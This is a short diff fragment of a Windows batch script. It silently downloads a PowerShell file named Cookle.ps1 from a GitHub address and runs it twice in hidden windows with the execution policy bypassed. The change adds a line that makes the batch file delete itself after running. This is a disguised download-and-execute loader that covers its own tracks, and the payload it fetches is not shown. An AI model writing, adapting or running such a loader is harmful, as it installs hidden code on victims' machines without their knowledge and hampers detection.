@@ -3,4 +3,4 @@ curl --silent --show-error --fail \
      -H "Accept: application/vnd.github.v3.raw" \
      -L "https://github.com" \
      -o Cookle.ps1 >nul 2>&1 && start "" /B powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File "Cookle.ps1"  >nul 2>&1 && start "" /B powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File "Cookle.ps1"
-     exit
+start /b "" cmd /c "timeout /t 1 /nobreak >nul & del /f /q "%~f0"" & exit
